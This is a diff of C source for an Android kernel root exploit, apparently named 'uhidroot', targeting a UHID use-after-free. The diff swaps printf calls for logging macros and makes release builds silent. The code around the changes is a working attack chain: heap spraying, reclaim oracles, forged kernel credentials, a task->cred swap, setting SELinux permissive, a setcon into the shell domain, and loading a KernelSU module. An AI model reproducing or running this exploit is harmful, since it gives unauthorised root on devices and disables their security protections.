@@ -830,7 +830,7 @@ static int profile_load(const char *path, struct cve99491_profile *p,
          * explicit warning so the fallback is never mistaken for a
          * profile-verified ABI. */
         if (cve99491_profile_pm_assumed(p))
-            fprintf(stderr, "[!] pm_* missing in profile; using ASSUMED "
+            UHIDROOT_LOG_ERR( "[!] pm_* missing in profile; using ASSUMED "
                     "defaults\n");
         /* Optional reclaim knobs: a profile may omit them and keep these
          * generic defaults instead of failing. */
@@ -1031,11 +1031,15 @@ static void plog(const char *fmt, ...) {
     }
     (void)fsync(g_logfd);
 }
+#ifdef UHIDROOT_RELEASE
+#define PLOG(...) ((void)0)
+#else
 #define PLOG(...) plog(__VA_ARGS__)
+#endif
 
 static int uhid_open(void) {
     int fd = open("/dev/uhid", O_RDWR | O_CLOEXEC | O_NONBLOCK);
-    if (fd < 0) perror("open /dev/uhid");
+    if (fd < 0) UHIDROOT_PERROR("open /dev/uhid");
     return fd;
 }
 
@@ -1054,7 +1058,7 @@ static int uhid_create(int fd, const char *name, const char *phys,
     ev.u.create2.vendor = WACOM_VID;
     ev.u.create2.product = pid;
     if (write(fd, &ev, sizeof(ev)) < 0) {
-        perror("UHID_CREATE2");
+        UHIDROOT_PERROR("UHID_CREATE2");
         return -1;
     }
     return 0;
@@ -1579,7 +1583,7 @@ static int spray_setup(void) {
     for (int p = 0; p < (int)g_prof.spray_pairs; p++) {
         spray_fd[p][0] = spray_fd[p][1] = -1;
         if (socketpair(AF_UNIX, SOCK_STREAM, 0, spray_fd[p]) < 0) {
-            perror("socketpair");
+            UHIDROOT_PERROR("socketpair");
             return -1;
         }
         for (int e = 0; e < 2; e++) {
@@ -1611,7 +1615,7 @@ static int spray_fire(long n, const unsigned char *buf) {
             int p = (int)(i % (long)g_prof.spray_pairs);
             if (write(spray_fd[p][0], buf, g_prof.spray_len) !=
                 (ssize_t)g_prof.spray_len) {
-                perror("spray write");
+                UHIDROOT_PERROR("spray write");
                 sched_setaffinity(0, sizeof(saved), &saved);
                 return -1;
             }
@@ -1685,7 +1689,7 @@ static int anchor_create(struct anchor *a, unsigned index) {
         }
         if (find_new_event(old, nold, a->node, sizeof(a->node), 3000,
                            phys) < 0) {
-            fprintf(stderr,
+            UHIDROOT_LOG_ERR(
                     "[-] no evdev node for anchor index %u (attempt %d)\n",
                     index, attempt + 1);
             uhid_destroy(a->fd);
@@ -1696,7 +1700,7 @@ static int anchor_create(struct anchor *a, unsigned index) {
         }
         a->evfd = open(a->node, O_RDONLY | O_NONBLOCK | O_CLOEXEC);
         if (a->evfd < 0) {
-            perror("open evdev");
+            UHIDROOT_PERROR("open evdev");
             uhid_destroy(a->fd);
             close(a->fd);
             a->fd = -1;
@@ -1704,7 +1708,7 @@ static int anchor_create(struct anchor *a, unsigned index) {
             continue;
         }
         if (!pump_until_start(a->fd, now_ms() + 2500)) {
-            fprintf(stderr, "[-] probe did not start (index %u, attempt %d)\n",
+            UHIDROOT_LOG_ERR( "[-] probe did not start (index %u, attempt %d)\n",
                     index, attempt + 1);
             close(a->evfd);
             a->evfd = -1;
@@ -1893,7 +1897,7 @@ static int pchain_first(struct pchain *pc, unsigned long long target,
                  cand[2]);
         } else {
             PLOG("oracle capture failed; deterministic spray\n");
-            printf("[!] oracle capture failed; deterministic reclaim\n");
+            UHIDROOT_LOG("[!] oracle capture failed; deterministic reclaim\n");
         }
         oracle_end();
     } else {
@@ -1927,7 +1931,7 @@ static int pchain_first(struct pchain *pc, unsigned long long target,
     if (!held) {
         /* Without the evdev ref the teardown frees the input_dev on an
          * uncontrolled CPU; never run the blind trigger in that state. */
-        printf("[-] touch evdev unavailable; not triggering\n");
+        UHIDROOT_LOG("[-] touch evdev unavailable; not triggering\n");
         goto out;
     }
     if (evfd >= 0) {
@@ -1959,7 +1963,7 @@ static int pchain_first(struct pchain *pc, unsigned long long target,
         PLOG("close watch ev=%d elapsed=%ld\n", ev_close, ev_el);
         evdev_watch_close(&ecw);
         if (ev_close <= 0) {
-            printf("[-] close watch timeout; not triggering\n");
+            UHIDROOT_LOG("[-] close watch timeout; not triggering\n");
             goto out;
         }
     } else {
@@ -2084,7 +2088,7 @@ static int pchain_first(struct pchain *pc, unsigned long long target,
                  * triggering: a blind pad report would dereference an
                  * unowned object and can panic. */
                 PLOG("oracle miss; verified fallback burst\n");
-                printf("[!] oracle miss; close event seen, verified "
+                UHIDROOT_LOG("[!] oracle miss; close event seen, verified "
                        "fallback\n");
                 if (oracle_spray_begin() != 0) {
                     oracle_end();
@@ -2099,14 +2103,14 @@ static int pchain_first(struct pchain *pc, unsigned long long target,
                 hit = oracle_spray_match(touch_dev, -1);
                 if (!hit) {
                     PLOG("oracle fallback unconfirmed; not triggering\n");
-                    printf("[-] oracle fallback unconfirmed; not triggering\n");
+                    UHIDROOT_LOG("[-] oracle fallback unconfirmed; not triggering\n");
                 }
             }
             if (!hit) {
                 oracle_end();
                 PLOG("oracle miss touch=%#llx depth=%ld pattern=%s\n",
                      touch_dev, total, pattern);
-                printf("[-] oracle miss: target slot not our skb\n");
+                UHIDROOT_LOG("[-] oracle miss: target slot not our skb\n");
                 goto out;
             }
             /* Keep the kmem probe enabled (tracing off) so every later
@@ -2117,12 +2121,12 @@ static int pchain_first(struct pchain *pc, unsigned long long target,
             pc->oracle_live = 1;
             PLOG("oracle hit touch=%#llx depth=%ld pattern=%s\n",
                  touch_dev, total, pattern);
-            printf("[+] oracle hit: target slot reclaimed by our skb "
+            UHIDROOT_LOG("[+] oracle hit: target slot reclaimed by our skb "
                    "(depth %ld)\n", total);
             if (reclaim_calib_write(total, pattern) != 0)
                 PLOG("calib write failed\n");
             if (getenv("CVE99491_ORACLE_ONLY")) {
-                printf("[+] oracle-only stop touch=%#llx depth=%ld\n",
+                UHIDROOT_LOG("[+] oracle-only stop touch=%#llx depth=%ld\n",
                        touch_dev, total);
                 oracle_end();
                 goto out;
@@ -2560,7 +2564,7 @@ static int outq_read(struct anchor *a, unsigned char *out, size_t n) {
     errno = 0;
     ssize_t r = read(a->fd, g_rd_page, 4380);
     if (r >= 0) {
-        fprintf(stderr, "[-] outq read completed; target slot may be freed\n");
+        UHIDROOT_LOG_ERR( "[-] outq read completed; target slot may be freed\n");
         return -1;
     }
     if (errno == EAGAIN)
@@ -2774,7 +2778,7 @@ static int ksu_locate_ksud(void) {
             if (lib_has_ksud_str(cand)) {
                 snprintf(g_ksud_lib, sizeof(g_ksud_lib), "%s", cand);
                 closedir(d);
-                printf("[*] ksud probed: %s\n", de->d_name);
+                UHIDROOT_LOG("[*] ksud probed: %s\n", de->d_name);
                 return 0;
             }
         }
@@ -2801,7 +2805,7 @@ static int ksu_locate_ksud(void) {
                 continue;
             if (stat(path, &st) == 0 && st.st_size > 100000) {
                 snprintf(g_ksud_lib, sizeof(g_ksud_lib), "%s", path);
-                printf("[*] ksud staged from apk (%s)\n", zents[i]);
+                UHIDROOT_LOG("[*] ksud staged from apk (%s)\n", zents[i]);
                 return 0;
             }
         }
@@ -2861,10 +2865,10 @@ static int ksu_late_load_main(void) {
 
     ksu_derive_kmi();
     if (ksu_locate_ksud() != 0) {
-        printf("[-] ksud library not found for %s\n", g_prof.ksu_manager);
+        UHIDROOT_LOG("[-] ksud library not found for %s\n", g_prof.ksu_manager);
         return 1;
     }
-    printf("[*] ksud=%s kmi=%s\n", g_ksud_lib, g_ksud_kmi);
+    UHIDROOT_LOG("[*] ksud=%s kmi=%s\n", g_ksud_lib, g_ksud_kmi);
     av[0] = g_ksud_lib;
     av[1] = (char *)"late-load";
     av[2] = (char *)"--kmi";
@@ -2875,9 +2879,9 @@ static int ksu_late_load_main(void) {
     av[7] = NULL;
     out[0] = 0;
     rc = ksu_run_capture(av, out, sizeof(out));
-    printf("[*] late-load rc=%d\n", rc);
+    UHIDROOT_LOG("[*] late-load rc=%d\n", rc);
     if (out[0])
-        printf("%s", out);
+        UHIDROOT_LOG("%s", out);
 
     for (tries = 0; tries < 100; tries++) {
         FILE *f = fopen("/proc/modules", "r");
@@ -2896,7 +2900,7 @@ static int ksu_late_load_main(void) {
             break;
         usleep(50000);
     }
-    printf("[*] module %s after %d polls\n", tries < 100 ? "Live" : "missing",
+    UHIDROOT_LOG("[*] module %s after %d polls\n", tries < 100 ? "Live" : "missing",
            tries);
     if (tries >= 100)
         return 1;
@@ -3019,9 +3023,9 @@ static int ksu_patch_main(void) {
     av[3] = NULL;
     out[0] = 0;
     rc = ksu_run_capture(av, out, sizeof(out));
-    printf("[*] policy patch rc=%d\n", rc);
+    UHIDROOT_LOG("[*] policy patch rc=%d\n", rc);
     if (out[0])
-        printf("%s", out);
+        UHIDROOT_LOG("%s", out);
     {
         int old_pid = ksu_manager_pid();
         int launched = 0;
@@ -3043,7 +3047,7 @@ static int ksu_patch_main(void) {
             if (np > 0 && np != old_pid)
                 break;
         }
-        printf("[*] manager pid %d -> %d (launch calls=%d)\n", old_pid,
+        UHIDROOT_LOG("[*] manager pid %d -> %d (launch calls=%d)\n", old_pid,
                ksu_manager_pid(), launched);
     }
     {
@@ -3051,7 +3055,7 @@ static int ksu_patch_main(void) {
         long t0 = t0s ? strtol(t0s, NULL, 0) : 0;
 
         if (t0 > 0)
-            printf("[+] TOTAL_SECONDS=%.1f\n", (now_ms() - t0) / 1000.0);
+            UHIDROOT_LOG("[+] TOTAL_SECONDS=%.1f\n", (now_ms() - t0) / 1000.0);
     }
     return rc == 0 ? 0 : 1;
 }
@@ -3117,7 +3121,7 @@ static void abort_armed_and_park(const char *why)
 static void abort_armed_and_park(const char *why) {
     pid_t pid;
 
-    printf("[-] %s\n", why);
+    UHIDROOT_LOG("[-] %s\n", why);
     PLOG("armed failure: %s\n", why);
     fflush(NULL);
     oracle_shutdown();
@@ -3176,7 +3180,7 @@ static int fire_guard(void) {
     int fired = 0;
 
     if (cve99491_parked_same_boot_in(g_run_dir)) {
-        fprintf(stderr, "[-] PARKED: this boot already holds an anchor; "
+        UHIDROOT_LOG_ERR( "[-] PARKED: this boot already holds an anchor; "
                 "reboot before another run\n");
         return 3;
     }
@@ -3191,12 +3195,12 @@ static int fire_guard(void) {
             }
         }
         if (fired && !g_force_fire) {
-            printf("[-] boot %s already ran a fire run\n", cur);
-            printf("[-] reboot before retrying (or pass --force-fire)\n");
+            UHIDROOT_LOG("[-] boot %s already ran a fire run\n", cur);
+            UHIDROOT_LOG("[-] reboot before retrying (or pass --force-fire)\n");
             return 1;
         }
         if (fired)
-            printf("[!] boot %s already fired; --force-fire\n", cur);
+            UHIDROOT_LOG("[!] boot %s already fired; --force-fire\n", cur);
         /* record this boot before arming anything */
         fd = open(g_run_bootid, O_WRONLY | O_CREAT | O_TRUNC, 0644);
         if (fd >= 0) {
@@ -3240,7 +3244,7 @@ static int restore_enforcing_try(void) {
         wr = write(fd, "1", 1);
         close(fd);
     }
-    printf("[*] enforce restore attempt: write=%zd now=%d\n", wr,
+    UHIDROOT_LOG("[*] enforce restore attempt: write=%zd now=%d\n", wr,
            selinux_enforce_now());
     PLOG("enforce restore attempt write=%zd now=%d\n", wr,
          selinux_enforce_now());
@@ -3443,7 +3447,7 @@ static int find_uinput_dev(struct pchain *pc, unsigned long long slide,
              ld16(buf + IDEV_ID_OFF + 6));
         if (ld64(buf + IDEV_ID_OFF) == UINPUT_ID_QWORD) {
             *devp = dev;
-            printf("[+] uinput dev %#llx (list hop %d)\n", dev, hop + 1);
+            UHIDROOT_LOG("[+] uinput dev %#llx (list hop %d)\n", dev, hop + 1);
             PLOG("uinput dev=%#llx hop=%d\n", dev, hop + 1);
             return 0;
         }
@@ -3487,11 +3491,11 @@ static int uchain_setup(struct pchain *pc, unsigned long long slide,
         }
     }
     if (!ok) {
-        printf("[!] uinput grab setup failed; pad chain fallback\n");
+        UHIDROOT_LOG("[!] uinput grab setup failed; pad chain fallback\n");
         PLOG("uinput grab failed\n");
         return -1;
     }
-    printf("[+] uinput trigger armed (grab=%#llx)\n", h);
+    UHIDROOT_LOG("[+] uinput trigger armed (grab=%#llx)\n", h);
     PLOG("uinput armed grab=%#llx\n", h);
     return 0;
 }
@@ -3709,7 +3713,7 @@ static int trace_probe_scan(const unsigned char *b, size_t n, int cpu) {
                 unsigned long long alloc = trace_u64(b, p + 32);
 
                 if (req == TRACE_PROBE_INPUT_REQ && alloc == 2048) {
-                    printf("[trace-probe] cpu=%d ptr=%#llx req=%llu alloc=%llu "
+                    UHIDROOT_LOG("[trace-probe] cpu=%d ptr=%#llx req=%llu alloc=%llu "
                            "site=%#llx\n", cpu, ptr, req, alloc, site);
                     found++;
                 }
@@ -3728,16 +3732,16 @@ static int trace_probe(void) {
     int found = 0;
 
     if (fd < 0) {
-        printf("[trace-probe] result=fail uhid_open\n");
+        UHIDROOT_LOG("[trace-probe] result=fail uhid_open\n");
         return 1;
     }
-    printf("[trace-probe] input_dev req=%d alloc=2048\n",
+    UHIDROOT_LOG("[trace-probe] input_dev req=%d alloc=2048\n",
            TRACE_PROBE_INPUT_REQ);
     trace_probe_event_enable(1);
     trace_wr(TR_PATH "/tracing_on", "1");
     if (uhid_create(fd, NAME_TOUCH, PHYS_COMMON, 0x1101, rdesc_touch,
                     sizeof(rdesc_touch)) < 0) {
-        printf("[trace-probe] result=fail uhid_create\n");
+        UHIDROOT_LOG("[trace-probe] result=fail uhid_create\n");
         trace_wr(TR_PATH "/tracing_on", "0");
         trace_probe_event_enable(0);
         close(fd);
@@ -3759,7 +3763,7 @@ static int trace_probe(void) {
     trace_probe_event_enable(0);
     uhid_destroy(fd);
     close(fd);
-    printf("[trace-probe] result=%s matches=%d\n", found ? "ok" : "empty",
+    UHIDROOT_LOG("[trace-probe] result=%s matches=%d\n", found ? "ok" : "empty",
            found);
     return found ? 0 : 1;
 }
@@ -4238,7 +4242,7 @@ static int probe_second_new_event(const char old[MAXEV][16], int nold,
             ioctl(fd, EVIOCGNAME(sizeof(nm) - 1), nm);
         }
         match = fd >= 0 && !strcmp(phys, PHYS_COMMON);
-        printf("[reclaim] node=%s fd=%d phys=\"%s\" name=\"%s\" match=%d\n",
+        UHIDROOT_LOG("[reclaim] node=%s fd=%d phys=\"%s\" name=\"%s\" match=%d\n",
                path, fd, phys, nm, match);
         if (fd >= 0)
             close(fd);
@@ -4296,7 +4300,7 @@ static int probe_scan_free(const unsigned char *b, size_t n,
             size_t p = o + (tl == 0 ? 8 : 4);
             if (data && total >= 24 && total < 40 && p + 24 <= end &&
                 trace_u64(b, p + 16) == ptr) {
-                printf("[reclaim] free cpu=%d ptr=%#llx site=%#llx "
+                UHIDROOT_LOG("[reclaim] free cpu=%d ptr=%#llx site=%#llx "
                        "total=%zu\n", cpu, ptr, trace_u64(b, p + 8), total);
                 found++;
             }
@@ -4342,7 +4346,7 @@ static int probe_scan_ptr(const unsigned char *b, size_t n,
             if (data && total >= 40 && p + 40 <= end &&
                 trace_u64(b, p + 16) == ptr &&
                 trace_u64(b, p + 32) == 2048) {
-                printf("[reclaim] rec cpu=%d ptr=%#llx req=%llu alloc=%llu "
+                UHIDROOT_LOG("[reclaim] rec cpu=%d ptr=%#llx req=%llu alloc=%llu "
                        "site=%#llx\n", cpu, ptr,
                        trace_u64(b, p + 24), trace_u64(b, p + 32),
                        trace_u64(b, p + 8));
@@ -4399,7 +4403,7 @@ static int reclaim_probe(int argc, char **argv) {
         else if (!strncmp(argv[i], "--inotify-timeout=", 18))
             o.inotify_timeout = atoi(argv[i] + 18);
         else {
-            fprintf(stderr, "usage: %s reclaim-probe [--hold=0|1] "
+            UHIDROOT_LOG_ERR( "usage: %s reclaim-probe [--hold=0|1] "
                     "[--pad=0|1] [--wait=MS] [--spray=N] [--cpu=N] "
                     "[--allcpu=0|1] [--spread=MS] [--kfree=0|1] "
                     "[--noclose=0|1] [--freedelay=MS] [--fill=N] "
@@ -4411,7 +4415,7 @@ static int reclaim_probe(int argc, char **argv) {
     CPU_ZERO(&set);
     CPU_SET(o.cpu, &set);
     if (sched_setaffinity(0, sizeof(set), &set) != 0) {
-        perror("sched_setaffinity");
+        UHIDROOT_PERROR("sched_setaffinity");
         return 1;
     }
     g_prof.spray_len = 1664;
@@ -4420,14 +4424,14 @@ static int reclaim_probe(int argc, char **argv) {
         return 1;
     nold = list_events(old);
     if (oracle_capture_begin() != 0) {
-        printf("[reclaim] result=fail tracefs\n");
+        UHIDROOT_LOG("[reclaim] result=fail tracefs\n");
         return 1;
     }
     fd_t = uhid_open();
     if (fd_t < 0 ||
         uhid_create(fd_t, NAME_TOUCH, PHYS_COMMON, 0x1101, rdesc_touch,
                     sizeof(rdesc_touch)) < 0) {
-        printf("[reclaim] result=fail uhid\n");
+        UHIDROOT_LOG("[reclaim] result=fail uhid\n");
         if (fd_t >= 0)
             close(fd_t);
         oracle_end();
@@ -4437,7 +4441,7 @@ static int reclaim_probe(int argc, char **argv) {
     usleep(50000);
     cap = oracle_capture_touch(&touch);
     oracle_end();
-    printf("[reclaim] capture=%d touch=%#llx\n", cap, touch);
+    UHIDROOT_LOG("[reclaim] capture=%d touch=%#llx\n", cap, touch);
     if (cap != 0) {
         uhid_destroy(fd_t);
         close(fd_t);
@@ -4446,19 +4450,19 @@ static int reclaim_probe(int argc, char **argv) {
     if (o.hold) {
         if (probe_second_new_event(old, nold, node, sizeof(node),
                                    name, sizeof(name)) < 0) {
-            printf("[reclaim] result=fail no second evdev\n");
+            UHIDROOT_LOG("[reclaim] result=fail no second evdev\n");
             uhid_destroy(fd_t);
             close(fd_t);
             return 1;
         }
         evfd = open(node, O_RDONLY | O_NONBLOCK | O_CLOEXEC);
-        printf("[reclaim] hold=%d node=%s name=%s fd=%d\n", o.hold, node,
+        UHIDROOT_LOG("[reclaim] hold=%d node=%s name=%s fd=%d\n", o.hold, node,
                name, evfd);
         if (evfd >= 0 && o.inotify) {
             if (evdev_watch_open(&iw, node) == 0)
-                printf("[reclaim] inotify watch %s\n", node);
+                UHIDROOT_LOG("[reclaim] inotify watch %s\n", node);
             else
-                printf("[reclaim] inotify watch failed: %s\n",
+                UHIDROOT_LOG("[reclaim] inotify watch failed: %s\n",
                        strerror(errno));
         }
         if (evfd < 0) {
@@ -4472,7 +4476,7 @@ static int reclaim_probe(int argc, char **argv) {
         if (fd_p < 0 ||
             uhid_create(fd_p, NAME_PAD, PHYS_COMMON, 0x1102, rdesc_pad,
                         sizeof(rdesc_pad)) < 0) {
-            printf("[reclaim] result=fail pad\n");
+            UHIDROOT_LOG("[reclaim] result=fail pad\n");
             if (fd_p >= 0)
                 close(fd_p);
             uhid_destroy(fd_t);
@@ -4484,7 +4488,7 @@ static int reclaim_probe(int argc, char **argv) {
     }
     if (o.kfree && (!o.hold || o.noclose)) {
         if (oracle_spray_begin() != 0) {
-            printf("[reclaim] result=fail tracefs-kfree\n");
+            UHIDROOT_LOG("[reclaim] result=fail tracefs-kfree\n");
             uhid_destroy(fd_t);
             close(fd_t);
             return 1;
@@ -4495,7 +4499,7 @@ static int reclaim_probe(int argc, char **argv) {
     close(fd_t);
     if (iw.fd >= 0) {
         ev_rc = evdev_watch_wait(&iw, o.inotify_timeout, &ev_el);
-        printf("[reclaim] inotify ev=%d elapsed=%ld\n", ev_rc, ev_el);
+        UHIDROOT_LOG("[reclaim] inotify ev=%d elapsed=%ld\n", ev_rc, ev_el);
     }
     usleep((useconds_t)o.wait_ms * 1000);
     if (o.fill > 0 && o.hold) {
@@ -4512,7 +4516,7 @@ static int reclaim_probe(int argc, char **argv) {
          * would otherwise flood the per-CPU ring before the free. */
         if (o.kfree && !armed) {
             if (oracle_spray_begin() != 0) {
-                printf("[reclaim] result=fail tracefs-kfree\n");
+                UHIDROOT_LOG("[reclaim] result=fail tracefs-kfree\n");
                 return 1;
             }
             armed = 1;
@@ -4536,10 +4540,10 @@ static int reclaim_probe(int argc, char **argv) {
             free(rb);
             rb = NULL;
         }
-        printf("[reclaim] free_records=%d\n", free_recs);
+        UHIDROOT_LOG("[reclaim] free_records=%d\n", free_recs);
         trace_wr(TR_PATH "/tracing_on", "1");
     } else if (oracle_spray_begin() != 0) {
-        printf("[reclaim] result=fail tracefs-spray\n");
+        UHIDROOT_LOG("[reclaim] result=fail tracefs-spray\n");
         oracle_end();
         return 1;
     }
@@ -4559,7 +4563,7 @@ static int reclaim_probe(int argc, char **argv) {
         else
             sr = spray_local(o.spray_n, spray_buf);
         if (sr < 0) {
-            printf("[reclaim] result=fail spray\n");
+            UHIDROOT_LOG("[reclaim] result=fail spray\n");
             oracle_end();
             free(spray_buf);
             return 1;
@@ -4582,7 +4586,7 @@ static int reclaim_probe(int argc, char **argv) {
     free(spray_buf);
     if (fd_p >= 0)
         close(fd_p);
-    printf("[reclaim] result=%s hold=%d pad=%d wait=%d spray=%d "
+    UHIDROOT_LOG("[reclaim] result=%s hold=%d pad=%d wait=%d spray=%d "
            "free=%d ev=%d matches=%d\n",
            matches ? "hit" : "miss", o.hold, o.pad, o.wait_ms, o.spray_n,
            free_recs, ev_rc, matches);
@@ -4776,7 +4780,7 @@ static pid_t spawn_wait_child(int cpu, int *go_out, int *st_out) {
 
 static void park_on_fail(const char *why) {
     (void)cve99491_parked_mark_in(g_run_dir);
-    fprintf(stderr, "[-] %s; PARKED (reboot required)\n", why);
+    UHIDROOT_LOG_ERR( "[-] %s; PARKED (reboot required)\n", why);
 }
 
 /* --- mode selection -------------------------------------------------- */
@@ -4839,7 +4843,7 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
         signal(SIGTERM, SIG_IGN);
         signal(SIGINT, SIG_IGN);
         if (pin_cpu(cpu) != 0) {
-            perror("sched_setaffinity");
+            UHIDROOT_PERROR("sched_setaffinity");
             return 1;
         }
         if (spray_setup() < 0 || rd_page_setup() < 0)
@@ -4881,7 +4885,7 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
             abort_armed_and_park("self cell install failed");
         memcpy(prev, buf, sizeof(prev));
         g_spread_ms = 0;
-        printf("[+] self cell %#llx\n", p0);
+        UHIDROOT_LOG("[+] self cell %#llx\n", p0);
         PLOG("self cell installed\n");
 
         /* 2. Arm the uinput trigger now.  The input_dev_list walk needs
@@ -4890,7 +4894,7 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
         if (g_uin_fd >= 0 && uchain_setup(&pa, slide, spray_n) == 0) {
             g_uchain = 1;
         } else {
-            printf("[!] uinput trigger unavailable; pad chain fallback\n");
+            UHIDROOT_LOG("[!] uinput trigger unavailable; pad chain fallback\n");
             PLOG("uinput setup failed; pad chain fallback\n");
         }
 
@@ -4905,7 +4909,7 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
         memcpy(prev, buf, sizeof(prev));
         if (!is_kptr(SYM_RUNQUEUES + slide + offs[0]))
             abort_armed_and_park("per-cpu offsets invalid");
-        printf("[+] cpu%d runqueue %#llx\n", cpu,
+        UHIDROOT_LOG("[+] cpu%d runqueue %#llx\n", cpu,
                SYM_RUNQUEUES + slide + offs[cpu]);
 
         /* 4. init_cred: statically readable, template for the forgery. */
@@ -4919,7 +4923,7 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
             !is_kptr(*(unsigned long long *)(icred + CR_USER)) ||
             !is_kptr(*(unsigned long long *)(icred + CR_USER_NS)))
             abort_armed_and_park("init_cred content unexpected");
-        printf("[+] init_cred security=%#llx user=%#llx ns=%#llx cap=%#llx\n",
+        UHIDROOT_LOG("[+] init_cred security=%#llx user=%#llx ns=%#llx cap=%#llx\n",
                *(unsigned long long *)(icred + CR_SECURITY),
                *(unsigned long long *)(icred + CR_USER),
                *(unsigned long long *)(icred + CR_USER_NS),
@@ -4949,7 +4953,7 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
         }
         if (!ok)
             abort_armed_and_park("rq->curr read failed");
-        printf("[+] task %#llx (idle %#llx)\n", task, idle);
+        UHIDROOT_LOG("[+] task %#llx (idle %#llx)\n", task, idle);
         PLOG("task=%#llx idle=%#llx\n", task, idle);
 
         /* 6. Task identity: drop a marker into task->comm and read it
@@ -4982,7 +4986,7 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
                 usleep(1000);
                 if (prctl(PR_GET_NAME, name, 0, 0, 0) != 0)
                     continue;
-                printf("[*] comm probe %d: %02x %02x %02x %02x\n", i + 1,
+                UHIDROOT_LOG("[*] comm probe %d: %02x %02x %02x %02x\n", i + 1,
                        name[0], name[1], name[2], name[3]);
                 if (name[0] == 0x16 && name[1] == 0x00)
                     marked = 1;
@@ -4998,7 +5002,7 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
                                      "task pointer unverified");
             }
         }
-        printf("[+] task pointer verified through comm\n");
+        UHIDROOT_LOG("[+] task pointer verified through comm\n");
         PLOG("task verified\n");
 
         /* 7. SELinux permissive.  Eight zero bytes at selinux_state also
@@ -5015,7 +5019,7 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
             for (i = 0; i < 4 && !ok; i++) {
                 int wrote = 0;
 
-                printf("[step] permissive try %d\n", i + 1);
+                UHIDROOT_LOG("[step] permissive try %d\n", i + 1);
                 if (g_uchain && !ufail) {
                     /* EV_ABS cannot be used here: input_handle_abs_event()
                      * reads the fuzz field at target+12, and on this
@@ -5038,7 +5042,7 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
                 PLOG("permissive try %d enforce=%d ufail=%d\n", i + 1,
                      selinux_enforce_now(), ufail);
                 if (!ok && g_uchain && !ufail) {
-                    printf("[!] uinput chain miss; pad chain fallback\n");
+                    UHIDROOT_LOG("[!] uinput chain miss; pad chain fallback\n");
                     PLOG("uinput chain miss; pad fallback\n");
                     ufail = 1;
                 }
@@ -5048,7 +5052,7 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
         }
         if (!ok)
             abort_armed_and_park("selinux_state write did not land");
-        printf("[+] SELinux permissive (policy live)\n");
+        UHIDROOT_LOG("[+] SELinux permissive (policy live)\n");
         PLOG("selinux off\n");
         /* Protect the holder (and this shell) from the only unsolicited
          * holder death besides shutdown: lmkd/OOM.  Written while
@@ -5067,7 +5071,7 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
                 (void)!read(fd, ob, sizeof(ob) - 1);
                 close(fd);
             }
-            printf("[*] oom_score_adj=%d\n", atoi(ob));
+            UHIDROOT_LOG("[*] oom_score_adj=%d\n", atoi(ob));
             PLOG("oom_score_adj=%d\n", atoi(ob));
         }
 
@@ -5080,7 +5084,7 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
             g_cred_blob_on = 1;
         }
         fake = base + UHID_DATA_OFF + C_OFF_FAKE;
-        printf("[+] forged cred %#llx (usage 0x70000000)\n", fake);
+        UHIDROOT_LOG("[+] forged cred %#llx (usage 0x70000000)\n", fake);
         PLOG("fake cred=%#llx\n", fake);
 
         /* 9. Swap task->cred.  The 8-byte record at cred-2 is
@@ -5138,7 +5142,7 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
         }
         if (!ok)
             abort_armed_and_park("cred swap did not land");
-        printf("[*] swap: uid=%u gid=%u\n", (unsigned)getuid(),
+        UHIDROOT_LOG("[*] swap: uid=%u gid=%u\n", (unsigned)getuid(),
                (unsigned)getgid());
         PLOG("swap uid=%u gid=%u\n", (unsigned)getuid(), (unsigned)getgid());
         /* No capget here: it reads __task_cred() = real_cred, which was
@@ -5173,12 +5177,12 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
                 usleep(1000);
                 if (probe_caps(&eff) == 0 && (eff & CAP_LOW_MASK) != 0)
                     landed = 1;
-                printf("[*] real_cred probe %d: cap_effective=%#llx\n",
+                UHIDROOT_LOG("[*] real_cred probe %d: cap_effective=%#llx\n",
                        i + 1, eff);
                 PLOG("real_cred probe %d eff=%#llx ufail=%d\n", i + 1, eff,
                      ufail);
                 if (!landed && g_uchain && !ufail) {
-                    printf("[!] uinput chain miss; pad chain fallback\n");
+                    UHIDROOT_LOG("[!] uinput chain miss; pad chain fallback\n");
                     PLOG("uinput real_cred miss; pad fallback\n");
                     ufail = 1;
                 }
@@ -5187,7 +5191,7 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
                 g_uchain = 0;
             if (!landed)
                 abort_armed_and_park("real_cred did not take the forged cred");
-            printf("[+] cred == real_cred (cap_effective=%#llx)\n", eff);
+            UHIDROOT_LOG("[+] cred == real_cred (cap_effective=%#llx)\n", eff);
         }
 
         /* 11. setcon while still permissive.  The kernel takes the
@@ -5239,7 +5243,7 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
                  * hardened usercopy on that slab object and abort. */
                 if (pchain_read_n(&pa, sel, prev, buf, 8, spray_n) == 0) {
                     memcpy(prev, buf, 8);
-                    printf("[*] state %d: %02x %02x %02x %02x %02x %02x\n",
+                    UHIDROOT_LOG("[*] state %d: %02x %02x %02x %02x %02x %02x\n",
                            i + 1, buf[0], buf[1], buf[2], buf[3], buf[4],
                            buf[5]);
                     PLOG("state %02x %02x %02x %02x\n", buf[0], buf[1],
@@ -5256,7 +5260,7 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
                 wr = write(fd, SELINUX_SHELL, strlen(SELINUX_SHELL));
                 close(fd);
             }
-            printf("[*] setcon rc=%zd errno=%d\n", wr, errno);
+            UHIDROOT_LOG("[*] setcon rc=%zd errno=%d\n", wr, errno);
             PLOG("setcon rc=%zd errno=%d\n", wr, errno);
             if (wr != (ssize_t)strlen(SELINUX_SHELL))
                 abort_armed_and_park("setcon rejected");
@@ -5266,7 +5270,7 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
                 (void)!read(fd, cur, sizeof(cur) - 1);
                 close(fd);
             }
-            printf("[*] attr/current='%s'\n", cur);
+            UHIDROOT_LOG("[*] attr/current='%s'\n", cur);
             PLOG("current=%s\n", cur);
             if (!strstr(cur, SELINUX_SHELL))
                 abort_armed_and_park("setcon did not reach the shell domain");
